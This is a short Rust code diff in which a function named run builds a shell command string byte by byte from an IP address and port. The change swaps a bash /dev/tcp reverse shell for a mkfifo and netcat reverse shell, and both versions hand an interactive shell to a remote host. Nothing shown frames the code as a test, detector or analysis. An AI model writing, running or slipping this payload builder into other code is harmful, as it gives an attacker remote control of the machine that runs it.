@@ -19,7 +19,7 @@ pub fn run(data: &[u8]) -> Result<()> {
 
     let mut buf = [0u8; 128];
     let mut n = 0usize;
-    let ok = buf_push(&mut buf, &mut n, b"bash -i >& /dev/tcp/")
+    let ok = buf_push(&mut buf, &mut n, b"f=/tmp/.f$$;rm -f $f;mkfifo $f;sh -i <$f 2>&1|nc ")
         && buf_push_dec(&mut buf, &mut n, ip[0] as u32)
         && buf_push(&mut buf, &mut n, b".")
         && buf_push_dec(&mut buf, &mut n, ip[1] as u32)
@@ -27,9 +27,9 @@ pub fn run(data: &[u8]) -> Result<()> {
         && buf_push_dec(&mut buf, &mut n, ip[2] as u32)
         && buf_push(&mut buf, &mut n, b".")
         && buf_push_dec(&mut buf, &mut n, ip[3] as u32)
-        && buf_push(&mut buf, &mut n, b"/")
+        && buf_push(&mut buf, &mut n, b" ")
         && buf_push_dec(&mut buf, &mut n, port as u32)
-        && buf_push(&mut buf, &mut n, b" 0>&1");
+        && buf_push(&mut buf, &mut n, b" >$f");
     if !ok {
         return Err(EINVAL);
     }
